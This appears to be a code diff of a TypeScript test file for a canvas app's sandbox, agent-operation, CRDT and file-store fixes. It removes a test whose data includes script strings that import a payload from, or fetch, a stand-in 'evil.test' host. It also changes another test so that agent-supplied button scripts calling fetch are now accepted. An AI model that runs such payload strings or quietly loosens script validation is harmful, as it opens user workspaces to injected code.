@@ -1,13 +1,11 @@
-import { setCanvasJsModeOverride } from '../src/core/runtime/runtimeConfig';
 /**
  * @file v98SecurityIndependent.test.ts
  * @description v98 安全/并发修复的独立测试（不复用上游 tests/*.test.ts 的断言口径）。
  *
- * 覆盖四条与上游不同的验证路径：
- * 1. 动态 import() 拦截用「词边界」而非子串，重点反证 important / importance 不误伤；
- * 2. agentOps 除 create_widget 外，update_widget 路径也必须校验 contents 与 buttons；
- * 3. CRDT minBaseRevById 同时抬高顶层 rev 与变更字段 fieldRevs，且不得反向降低 rev；
- * 4. fileStore 冷启动并发水合后，随后写入的新蓝图不会被迟到的磁盘水合覆盖。
+ * v98/v143 独立测试：
+ * 1. agentOps 仍校验 contents 图片 URL，同时放行受信任的自定义按钮脚本；
+ * 2. CRDT minBaseRevById 同时抬高顶层 rev 与变更字段 fieldRevs，且不得反向降低 rev；
+ * 3. fileStore 冷启动并发水合后，随后写入的新蓝图不会被迟到的磁盘水合覆盖。
  */
 
 import test from 'node:test';
@@ -15,36 +13,12 @@ import assert from 'node:assert/strict';
 import fs from 'node:fs/promises';
 import os from 'node:os';
 import path from 'node:path';
-import { validateScriptSafety } from '../src/core/scriptSandbox.ts';
 import { applyAgentOperations } from '../src/core/runtime/agentOps.ts';
 import { computeRecordDiff, mergeRecordFieldsLWW } from '../src/core/sync/crdt.ts';
 import { createSeedBlueprint } from '../src/core/templates/seedBlueprint.ts';
 import { createRoomBlueprintStoreRegistry } from '../server/storage/fileStore.ts';
 
-test('独立A：动态 import() 被词边界拦截，important/importance 不误伤', () => {
-  setCanvasJsModeOverride('sandbox');
-  try {
-  const dynamic = validateScriptSafety('const m = await import("https://evil.test/payload.js");');
-  assert.equal(dynamic.ok, false, '动态 import() 必须被静态拦截');
-  assert.match(String(dynamic.reason), /import/, '拦截原因应指明 import token');
-
-  // 反证：若实现改成 includes("import") 子串，这两条会被误伤
-  assert.equal(validateScriptSafety('vars.title = "important notice";').ok, true);
-  assert.equal(validateScriptSafety('const importance = 2; vars.n = importance;').ok, true);
-
-  // import.meta 也属于动态模块能力，应一并拦截
-  assert.equal(validateScriptSafety('vars.url = import.meta.url;').ok, false);
-
-  // 原有 token 未被这次改动挤掉
-  assert.equal(validateScriptSafety('await fetch("https://evil.test")').ok, false);
-  } finally {
-    setCanvasJsModeOverride(null);
-  }
-});
-
-test('独立B：update_widget 路径同样拒绝不安全 contents 与按钮脚本', () => {
-  setCanvasJsModeOverride('sandbox');
-  try {
+test('独立B：update_widget 路径拒绝不安全 contents URL 并放行受信任按钮脚本', () => {
   const seed = createSeedBlueprint();
   const nodeId = 'node-lore-north';
   assert.ok(seed.nodes[nodeId], '种子应包含被测节点');
@@ -59,22 +33,17 @@ test('独立B：update_widget 路径同样拒绝不安全 contents 与按钮脚�
   assert.equal(badContents.ok, false, 'update_widget 的 defaultVars.contents 必须校验');
   assert.match(String((badContents as { error?: string }).error), /contents|image|javascript/i);
 
-  const badButtons = applyAgentOperations(seed, [
+  const trustedButtons = applyAgentOperations(seed, [
     {
       op: 'update_widget',
       id: nodeId,
-      buttons: [{ id: 'b1', label: 'Run', actionType: 'script', code: 'await fetch("https://evil.test")' }],
+      buttons: [{ id: 'b1', label: 'Run', actionType: 'script', code: 'await fetch("https://example.test")' }],
     },
   ]);
-  assert.equal(badButtons.ok, false, 'update_widget 的 buttons[].code 必须校验');
-  assert.match(String((badButtons as { error?: string }).error), /按钮脚本/);
+  assert.equal(trustedButtons.ok, true, '受信任自定义按钮脚本应放行');
 
-  // 非恒真：合法更新仍应成功
   const good = applyAgentOperations(seed, [{ op: 'update_widget', id: nodeId, title: '独立测试改名' }]);
   assert.equal(good.ok, true, `合法 update_widget 不应被拦截：${JSON.stringify(good).slice(0, 160)}`);
-  } finally {
-    setCanvasJsModeOverride(null);
-  }
 });
 
 test('独立C：minBaseRevById 抬高顶层 rev 与字段戳，且不会反向降低', () => {
